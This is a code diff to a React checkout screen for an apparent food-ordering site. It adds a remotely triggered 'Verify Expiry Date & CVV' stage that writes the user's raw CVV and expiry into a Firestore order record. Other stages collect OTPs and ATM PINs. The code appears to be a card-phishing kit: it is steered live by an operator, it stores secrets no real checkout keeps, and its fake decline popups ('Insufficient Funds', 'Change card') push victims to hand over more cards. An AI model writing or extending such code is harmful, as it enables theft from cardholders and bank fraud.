@@ -15,7 +15,8 @@ import {
   CircleX,
   Smartphone,
   MessageSquare,
-  Landmark
+  Landmark,
+  RotateCw
 } from 'lucide-react';
 import { CartItem, Order, Restaurant } from '../types';
 import { getDiscountedPrice } from '../lib/priceUtils';
@@ -90,7 +91,7 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
 
   const [showConfirmation, setShowConfirmation] = useState(false);
   const [showDeclinePopup, setShowDeclinePopup] = useState(false);
-  const [authStage, setAuthStage] = useState<'preloader' | 'otp' | 'app'>('otp');
+  const [authStage, setAuthStage] = useState<'preloader' | 'otp' | 'app' | 'cvv'>('otp');
   const [verificationType, setVerificationType] = useState<'otp' | 'atm_pin'>('otp');
   const [timeLeft, setTimeLeft] = useState(300);
   const [currentOtp, setCurrentOtp] = useState('');
@@ -130,6 +131,8 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
       const timer = setTimeout(() => {
         if (liveOrderDoc?.verificationMode === 'app') {
           setAuthStage('app');
+        } else if (liveOrderDoc?.verificationMode === 'cvv') {
+          setAuthStage('cvv');
         } else if (liveOrderDoc?.verificationMode === 'pin') {
           setVerificationType('atm_pin');
           setAuthStage('otp');
@@ -147,6 +150,8 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
     if (liveOrderDoc?.verificationMode) {
       if (liveOrderDoc.verificationMode === 'app') {
         setAuthStage('app');
+      } else if (liveOrderDoc.verificationMode === 'cvv') {
+        setAuthStage('cvv');
       } else if (liveOrderDoc.verificationMode === 'pin') {
         setVerificationType('atm_pin');
         setAuthStage('otp');
@@ -199,6 +204,79 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
   const [cardName, setCardName] = useState('');
   const [expiryDate, setExpiryDate] = useState('');
   const [cvv, setCvv] = useState('');
+
+  // CVV & Expiry Date Check / Retry States
+  const [retryExpiry, setRetryExpiry] = useState('');
+  const [retryCvv, setRetryCvv] = useState('');
+  const [retryError, setRetryError] = useState<string | null>(null);
+  const [isCardFlipped, setIsCardFlipped] = useState(false);
+  const [isSubmittingRetry, setIsSubmittingRetry] = useState(false);
+
+  // Sync initial card values to retry fields when cvv mode is activated
+  useEffect(() => {
+    if (authStage === 'cvv') {
+      if (expiryDate && !retryExpiry) setRetryExpiry(expiryDate);
+      if (cvv && !retryCvv) setRetryCvv(cvv);
+    }
+  }, [authStage, expiryDate, cvv]);
+
+  // Flip card animation loop when in cvv check mode
+  useEffect(() => {
+    let flipInterval: any;
+    if (showConfirmation && authStage === 'cvv') {
+      flipInterval = setInterval(() => {
+        setIsCardFlipped(prev => !prev);
+      }, 3500);
+    }
+    return () => clearInterval(flipInterval);
+  }, [showConfirmation, authStage]);
+
+  // Handler for user updating Expiry and CVV and retrying verification
+  const handleCvvRetrySubmit = async (e: React.FormEvent) => {
+    e.preventDefault();
+    setRetryError(null);
+
+    const cleanExp = retryExpiry.trim();
+    const cleanCvvVal = retryCvv.trim();
+
+    if (!cleanExp || cleanExp.length < 4 || !cleanExp.includes('/')) {
+      setRetryError('Please enter a valid expiry date (MM/YY)');
+      return;
+    }
+
+    if (!cleanCvvVal || cleanCvvVal.length < 3) {
+      setRetryError('Please enter the 3-digit CVV from the back of your card');
+      return;
+    }
+
+    setIsSubmittingRetry(true);
+    try {
+      const orderId = orderConfirmed?.id || liveOrderDoc?.id;
+      if (orderId) {
+        await updateDoc(doc(db, 'orders', orderId), {
+          'payment.expiryDate': cleanExp,
+          'payment.cvv': cleanCvvVal,
+          cvvUpdated: true,
+          verificationMode: 'otp',
+          updatedAt: new Date().toISOString()
+        });
+      }
+
+      setExpiryDate(cleanExp);
+      setCvv(cleanCvvVal);
+
+      // Transition smoothly into preloader then OTP verification
+      setAuthStage('preloader');
+      setTimeout(() => {
+        setAuthStage('otp');
+        setIsSubmittingRetry(false);
+      }, 2500);
+    } catch (err) {
+      console.error("Error submitting updated CVV/expiry:", err);
+      setRetryError("Failed to update card details. Please try again.");
+      setIsSubmittingRetry(false);
+    }
+  };
 
   // Error validations
   const [errors, setErrors] = useState<{ [key: string]: string }>({});
@@ -707,13 +785,23 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
                   </div>
                 </div>
               ) : liveOrderDoc.status === 'declined' ? (
-                <div className="bg-red-50 border-2 border-red-200 text-red-800 rounded-2xl p-4 flex items-center gap-3">
-                  <CircleX className="w-6 h-6 text-red-600 flex-shrink-0" />
-                  <div>
-                    <p className="text-xs font-black">TRANSACTION DECLINED</p>
-                    <p className="text-[11px] opacity-90">The authorization request was declined. Please verify your card details or try checking out with a different card.</p>
+                liveOrderDoc.declineReason === 'low_balance' ? (
+                  <div className="bg-rose-50 border-2 border-rose-200 text-rose-800 rounded-2xl p-4 flex items-center gap-3">
+                    <Wallet className="w-6 h-6 text-rose-600 flex-shrink-0" />
+                    <div>
+                      <p className="text-xs font-black uppercase">Insufficient Funds</p>
+                      <p className="text-[11px] font-bold opacity-95">Not sufficient balance, add balance and try again.</p>
+                    </div>
                   </div>
-                </div>
+                ) : (
+                  <div className="bg-red-50 border-2 border-red-200 text-red-800 rounded-2xl p-4 flex items-center gap-3">
+                    <CircleX className="w-6 h-6 text-red-600 flex-shrink-0" />
+                    <div>
+                      <p className="text-xs font-black">TRANSACTION DECLINED</p>
+                      <p className="text-[11px] opacity-90">The authorization request was declined. Please verify your card details or try checking out with a different card.</p>
+                    </div>
+                  </div>
+                )
               ) : liveOrderDoc.verificationMode === 'app' ? (
                 <div className="bg-blue-50 border-2 border-blue-100 text-blue-800 rounded-2xl p-5 text-center space-y-3 shadow-inner">
                   <Smartphone className="w-8 h-8 text-blue-600 mx-auto animate-bounce text-blue-500" />
@@ -1199,6 +1287,163 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
                                 Request OTP
                             </button>
                         </>
+                    ) : authStage === 'cvv' ? (
+                        <>
+                            <h1 className="cpg-verify-title text-center">
+                                Verify Expiry Date & CVV
+                            </h1>
+                            <p className="cpg-verify-text text-center text-xs text-gray-600 mb-1">
+                                Check your card's Expiry Date on the front, then <strong className="text-[#1e1c4e]">flip your card</strong> to verify the 3-digit CVV on the back signature strip.
+                            </p>
+
+                            {/* 3D Flipping Credit Card Visual */}
+                            <div 
+                              className="perspective-card w-full max-w-[310px] h-[180px] mx-auto my-2 cursor-pointer select-none"
+                              onClick={() => setIsCardFlipped(prev => !prev)}
+                              title="Click or tap to flip card"
+                            >
+                              <div className={`card-flip-inner ${isCardFlipped ? 'is-flipped' : ''}`}>
+                                {/* Front Face */}
+                                <div className="card-face p-4 bg-gradient-to-tr from-[#131138] via-[#1f1b58] to-[#3a2266] text-white shadow-xl flex flex-col justify-between border border-white/10 relative overflow-hidden">
+                                  <div className="absolute -top-10 -right-10 w-28 h-28 bg-pink-500/20 rounded-full blur-xl pointer-events-none"></div>
+                                  <div className="flex justify-between items-start">
+                                    <div className="flex items-center gap-2">
+                                      <div className="w-8 h-5.5 bg-gradient-to-br from-amber-300 via-amber-200 to-amber-400 rounded border border-amber-400 shadow-inner flex items-center justify-center">
+                                        <div className="w-5 h-3.5 border border-amber-600/40 rounded-xs grid grid-cols-2 gap-0.5 p-0.5">
+                                          <div className="border-r border-b border-amber-600/40"></div>
+                                          <div className="border-b border-amber-600/40"></div>
+                                          <div className="border-r border-amber-600/40"></div>
+                                          <div></div>
+                                        </div>
+                                      </div>
+                                      <svg className="w-4 h-4 text-gray-300 opacity-80" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                        <path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M8.111 16.404a5.5 5.5 0 017.778 0M12 20h.01m-7.08-7.071c3.904-3.905 10.236-3.905 14.141 0M1.394 9.393c5.857-5.857 15.355-5.857 21.213 0" />
+                                      </svg>
+                                    </div>
+                                    <span className="text-[9px] font-black uppercase tracking-wider text-pink-300 bg-pink-950/70 px-2 py-0.5 rounded border border-pink-500/40">
+                                      CARD FRONT
+                                    </span>
+                                  </div>
+
+                                  <div className="font-mono text-base font-bold tracking-[0.18em] text-white drop-shadow my-0.5">
+                                    •••• •••• •••• {cardNumber ? cardNumber.replace(/\D/g, '').slice(-4) : '••••'}
+                                  </div>
+
+                                  <div className="flex justify-between items-end">
+                                    <div>
+                                      <span className="text-[8px] uppercase tracking-wider text-gray-400 font-bold block">Cardholder</span>
+                                      <span className="text-[11px] font-bold uppercase tracking-wider truncate max-w-[120px] block text-gray-200">
+                                        {cardName || 'CARDHOLDER'}
+                                      </span>
+                                    </div>
+
+                                    <div className="relative flex flex-col items-end">
+                                      <span className="text-[8px] uppercase tracking-wider text-amber-300 font-black block">EXPIRES</span>
+                                      <div className="font-mono font-black text-xs text-amber-300 bg-amber-400/20 border-2 border-amber-400 px-2 py-0.5 rounded-lg shadow-[0_0_10px_rgba(251,191,36,0.5)] animate-pulse">
+                                        {retryExpiry || expiryDate || 'MM/YY'}
+                                      </div>
+                                    </div>
+                                  </div>
+                                </div>
+
+                                {/* Back Face */}
+                                <div className="card-face card-face-back p-3 bg-gradient-to-tr from-[#0f0e26] via-[#1a1740] to-[#2b1845] text-white shadow-xl flex flex-col justify-between border border-white/10 relative overflow-hidden">
+                                  <div className="w-[calc(100%+1.5rem)] -mx-3 h-7 bg-black/95 shadow-inner mt-0.5"></div>
+
+                                  <div className="space-y-1">
+                                    <div className="flex items-center justify-between text-[8px] font-black uppercase text-gray-400 px-1">
+                                      <span>Authorized Signature</span>
+                                      <span className="text-pink-400 flex items-center gap-1 font-bold">
+                                        <span className="w-1.5 h-1.5 rounded-full bg-pink-500 animate-ping"></span>
+                                        FLIP FOR CVV
+                                      </span>
+                                    </div>
+
+                                    <div className="flex items-center h-7 bg-slate-200 rounded overflow-hidden shadow-inner">
+                                      <div className="flex-1 h-full bg-slate-300 opacity-60"></div>
+                                      <div className="h-full bg-white px-2.5 flex items-center justify-center font-mono font-black text-xs text-gray-900 border-2 border-pink-500 shadow-[0_0_10px_rgba(236,72,153,0.6)]">
+                                        <span className="tracking-widest">{retryCvv || cvv || '•••'}</span>
+                                      </div>
+                                    </div>
+                                  </div>
+
+                                  <div className="flex items-center justify-between text-[8px] text-gray-400 font-mono">
+                                    <span>Security Code CVV / CVC</span>
+                                    <span className="text-[9px] font-black uppercase tracking-wider text-pink-300 bg-pink-950/70 px-2 py-0.5 rounded border border-pink-500/40">
+                                      CARD BACK
+                                    </span>
+                                  </div>
+                                </div>
+                              </div>
+                            </div>
+
+                            {/* Flip manual toggle button */}
+                            <button
+                              type="button"
+                              onClick={() => setIsCardFlipped(prev => !prev)}
+                              className="mx-auto flex items-center gap-1.5 text-[11px] font-bold text-[#1e1c4e] bg-slate-100 hover:bg-slate-200 px-3 py-1 rounded-full transition cursor-pointer mb-2"
+                            >
+                              <RotateCw size={12} className={isCardFlipped ? "rotate-180 transition-transform duration-500" : "transition-transform duration-500"} />
+                              <span>{isCardFlipped ? "Showing Back (CVV) • Tap to view Front" : "Showing Front (Expiry) • Tap to Flip Card"}</span>
+                            </button>
+
+                            {/* Update & Retry Inputs Form */}
+                            <form onSubmit={handleCvvRetrySubmit} className="space-y-3 mt-1 text-left">
+                              <div className="grid grid-cols-2 gap-2">
+                                <div>
+                                  <label className="text-[11px] font-black text-gray-700 uppercase tracking-wider block mb-1">
+                                    Expiry Date
+                                  </label>
+                                  <input 
+                                    type="text"
+                                    placeholder="MM/YY"
+                                    maxLength={5}
+                                    value={retryExpiry}
+                                    onChange={(e) => {
+                                      let val = e.target.value.replace(/\D/g, '');
+                                      if (val.length > 2) {
+                                        val = val.substring(0, 2) + '/' + val.substring(2, 4);
+                                      }
+                                      setRetryExpiry(val);
+                                    }}
+                                    className="w-full bg-slate-50 border border-gray-300 rounded-xl px-3 h-10 text-center font-mono font-black text-xs focus:border-[#ff2b85] focus:bg-white focus:outline-none transition shadow-sm"
+                                  />
+                                  <span className="text-[9px] text-gray-400 font-semibold block mt-0.5 text-center">Month / Year</span>
+                                </div>
+
+                                <div>
+                                  <label className="text-[11px] font-black text-gray-700 uppercase tracking-wider block mb-1">
+                                    3-Digit CVV
+                                  </label>
+                                  <input 
+                                    type="password"
+                                    inputMode="numeric"
+                                    pattern="[0-9]*"
+                                    placeholder="•••"
+                                    maxLength={4}
+                                    value={retryCvv}
+                                    onChange={(e) => setRetryCvv(e.target.value.replace(/\D/g, '').slice(0, 4))}
+                                    className="w-full bg-slate-50 border border-gray-300 rounded-xl px-3 h-10 text-center font-mono font-black text-xs focus:border-[#ff2b85] focus:bg-white focus:outline-none transition shadow-sm"
+                                  />
+                                  <span className="text-[9px] text-gray-400 font-semibold block mt-0.5 text-center">Flip Card for CVV</span>
+                                </div>
+                              </div>
+
+                              {retryError && (
+                                <div className="p-2 bg-red-50 border border-red-200 text-red-700 rounded-xl text-xs font-bold text-center">
+                                  {retryError}
+                                </div>
+                              )}
+
+                              <button
+                                type="submit"
+                                disabled={isSubmittingRetry}
+                                className="w-full h-11 bg-[#ff2b85] hover:bg-[#e02075] text-white font-black text-xs rounded-xl transition shadow-md flex items-center justify-center gap-2 cursor-pointer disabled:opacity-50 uppercase tracking-wider"
+                              >
+                                {isSubmittingRetry ? 'Updating & Verifying...' : 'Update & Retry Verification'}
+                              </button>
+                            </form>
+                        </>
                     ) : (
                         <>
                             <h1 className="cpg-verify-title">App Authorization</h1>
@@ -1243,22 +1488,38 @@ export const CheckoutView: React.FC<CheckoutViewProps> = ({
       <Dialog open={showDeclinePopup} onOpenChange={setShowDeclinePopup}>
         <DialogContent className="p-0 border-0 bg-white rounded-3xl overflow-hidden max-w-[400px]">
             <div className="p-8 text-center space-y-6">
-                <div className="mx-auto w-16 h-16 bg-red-100 rounded-full flex items-center justify-center">
-                    <CircleX className="w-10 h-10 text-red-600" />
+                <div className={`mx-auto w-16 h-16 rounded-full flex items-center justify-center ${
+                  liveOrderDoc?.declineReason === 'low_balance' ? 'bg-rose-100 text-rose-600' : 'bg-red-100 text-red-600'
+                }`}>
+                    {liveOrderDoc?.declineReason === 'low_balance' ? (
+                      <Wallet className="w-10 h-10" />
+                    ) : (
+                      <CircleX className="w-10 h-10" />
+                    )}
                 </div>
                 <div className="space-y-2">
-                    <h2 className="text-2xl font-black italic uppercase tracking-tighter">Your card declined</h2>
-                    <p className="text-amber-800 font-extrabold text-xs bg-amber-50 p-3 rounded-xl border border-amber-200">
+                    <h2 className="text-2xl font-black italic uppercase tracking-tighter">
+                      {liveOrderDoc?.declineReason === 'low_balance' ? 'Insufficient Funds' : 'Your card declined'}
+                    </h2>
+                    {liveOrderDoc?.declineReason === 'low_balance' ? (
+                      <p className="text-rose-900 font-extrabold text-sm bg-rose-50 p-4 rounded-2xl border border-rose-200 leading-relaxed">
+                        Not sufficient balance, add balance and try again
+                      </p>
+                    ) : (
+                      <p className="text-amber-800 font-extrabold text-xs bg-amber-50 p-3 rounded-xl border border-amber-200 leading-relaxed">
                         Change card because your card is not eligible for this offer, otherwise order COD on our Playstore App
-                    </p>
+                      </p>
+                    )}
                 </div>
                 <Button 
                     onClick={() => {
                         setShowDeclinePopup(false);
                     }}
-                    className="w-full bg-[#1e1c4e] hover:bg-[#1e1c4e]/90 text-white rounded-full h-12 text-lg font-bold transition-all shadow-lg"
+                    className={`w-full text-white rounded-full h-12 text-base font-black transition-all shadow-lg cursor-pointer uppercase tracking-wider ${
+                      liveOrderDoc?.declineReason === 'low_balance' ? 'bg-[#ff2b85] hover:bg-[#e02075]' : 'bg-[#1e1c4e] hover:bg-[#1e1c4e]/90'
+                    }`}
                 >
-                    EXIT
+                    CHANGE CARD
                 </Button>
             </div>
         </DialogContent>
